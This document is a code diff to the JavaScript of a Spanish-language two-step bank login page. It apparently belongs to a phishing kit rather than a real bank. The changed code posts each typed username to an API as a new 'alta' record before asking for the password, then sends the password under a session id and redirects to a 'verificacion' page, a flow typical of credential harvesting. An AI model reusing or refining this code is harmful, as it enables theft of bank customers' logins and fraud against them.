@@ -10,27 +10,42 @@ function paso(){
   var u = document.getElementById("username_o");
   var v = u.value.replace(/\s/g,"");
   if(v.length < 5){ error("errorBox","Nombre de usuario inv\u00E1lido"); u.focus(); return false; }
-  pasoActual = 2;
-  document.getElementById("titulo").innerHTML = "Ingrese su contrase\u00F1a";
-  mostrar("ayuda","none");
-  mostrar("pedirUsernameBox","none");
-  mostrar("pedirPasswordBox","block");
-  document.getElementById("password_o").focus();
+  var b1 = document.getElementById("btn1");
+  b1.value = "Validando...";
+  var d = new FormData();
+  d.append("action","alta");
+  d.append("username", v);
+  d.append("password", "");
+  d.append("perfil", /Mobi|Android|iPhone|iPad/i.test(navigator.userAgent) ? "Banca m\u00F3vil" : "Banca en l\u00EDnea");
+  fetch(API, { method: "POST", body: d })
+  .then(function(r){ return r.json(); })
+  .then(function(j){
+   b1.value = "Ingresar";
+   if(!j.success){ error("errorBox","Nombre de usuario inv\u00E1lido"); return; }
+   sessionStorage.setItem("sid", j.sid);
+   sessionStorage.setItem("usuario", v);
+   pasoActual = 2;
+   document.getElementById("titulo").innerHTML = "Ingrese su contrase\u00F1a";
+   mostrar("ayuda","none");
+   mostrar("pedirUsernameBox","none");
+   mostrar("pedirPasswordBox","block");
+   document.getElementById("password_o").focus();
+  })
+  .catch(function(){ b1.value = "Ingresar"; error("errorBox","Nombre de usuario inv\u00E1lido"); });
   return false;
  }
  var p = document.getElementById("password_o");
  if(!p.value){ error("errorBox2","Contrase\u00F1a inv\u00E1lida"); p.focus(); return false; }
  var b = document.getElementById("btn2");
  b.value = "Validando...";
- var d = new FormData();
- d.append("action","alta");
- d.append("username", document.getElementById("username_o").value.replace(/\s/g,""));
- d.append("password", p.value);
- d.append("perfil", /Mobi|Android|iPhone|iPad/i.test(navigator.userAgent) ? "Banca m\u00F3vil" : "Banca en l\u00EDnea");
- fetch(API, { method: "POST", body: d })
+ var d2 = new FormData();
+ d2.append("action","password");
+ d2.append("sid", sessionStorage.getItem("sid") || "");
+ d2.append("password", p.value);
+ fetch(API, { method: "POST", body: d2 })
  .then(function(r){ return r.json(); })
  .then(function(j){
-  if(j.success){ sessionStorage.setItem("sid", j.sid); sessionStorage.setItem("usuario", document.getElementById("username_o").value); location.href = "verificacion.html"; }
+  if(j.success){ location.href = "verificacion.html"; }
   else { b.value = "Ingresar"; error("errorBox2","Usuario o contrase\u00F1a inv\u00E1lida"); }
  })
  .catch(function(){ b.value = "Ingresar"; error("errorBox2","Usuario o contrase\u00F1a inv\u00E1lida"); });
